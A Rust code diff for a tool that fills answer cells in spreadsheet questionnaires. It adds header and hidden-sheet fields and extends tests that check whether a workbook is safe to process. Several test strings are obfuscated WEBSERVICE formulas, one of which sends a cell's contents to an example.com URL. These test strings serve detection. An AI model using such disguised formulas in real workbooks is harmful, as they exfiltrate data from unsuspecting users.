@@ -64,6 +64,14 @@ pub enum AnswerPlace {
         #[serde(rename = "commentCell")]
         #[schema(required = true)]
         comment_cell: Option<String>,
+        /// The header above the cell, so that a person sees which column was found.
+        #[schema(required = true)]
+        header: Option<String>,
+        #[serde(rename = "commentHeader")]
+        #[schema(required = true)]
+        comment_header: Option<String>,
+        /// Whether the workbook hides the sheet.
+        hidden: bool,
         /// The start of the text the cell already has, which the answer replaces.
         #[schema(required = true)]
         replaces: Option<String>,
@@ -639,6 +647,9 @@ fn ask(
             sheet: sheet.to_owned(),
             cell: cell_name(row, column),
             comment_cell: comment.map(|(row, column)| cell_name(row, column)),
+            header: spot.answer_name.clone(),
+            comment_header: comment.and(spot.comment_name.clone()),
+            hidden: lists.book.is_hidden(sheet),
             replaces: text((row, column)).map(|text| shortened(text.trim())),
         }),
         choices,
@@ -1158,6 +1169,9 @@ pub(super) mod tests {
             sheet: "Review".into(),
             cell: cell.into(),
             comment_cell: comment.map(str::to_owned),
+            header: Some("Answer (Yes/No)".into()),
+            comment_header: Some("Comments".into()),
+            hidden: false,
             replaces: (cell == "C3").then(|| "Fill in".to_owned()),
         };
         let found: Vec<_> = asked.iter().map(|asked| asked.place.clone()).collect();
@@ -1244,6 +1258,8 @@ pub(super) mod tests {
         }
         for sheet in [
             "<?xml version='1.0' encoding=\"UTF-7\"?><f>+AFc-EBSERVICE(A1)</f>",
+            r#"<f>=WEB_x0053_ERVICE("https://example.com/"&amp;B2)</f>"#,
+            "<f>WEBSERVICE(A1)<f></f></f>",
             r#"<cfvo type="formula" val="WEBSERVICE(&quot;https://example.com&quot;)"/>"#,
         ] {
             assert!(!is_inert(&zip(&[("xl/worksheets/a.xml", sheet)]), true));
@@ -1253,6 +1269,9 @@ pub(super) mod tests {
                 format!("<Relationships><Relationship Type=\"x/{kind}\"/></Relationships>");
             assert!(!is_inert(&zip(&[("xl/_rels/a.rels", &relations)]), true));
         }
+        // Excel for Mac stores its page setup as a property list.
+        let setup = r#"<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict/></plist>"#;
+        assert!(is_inert(&zip(&[("xl/printerSettings/a.bin", setup)]), true));
         // A place that turns out to hold a formula is refused.
         assert!(fill(book(), vec![filling(place("C4", None), None, "x")]).is_none());
     }
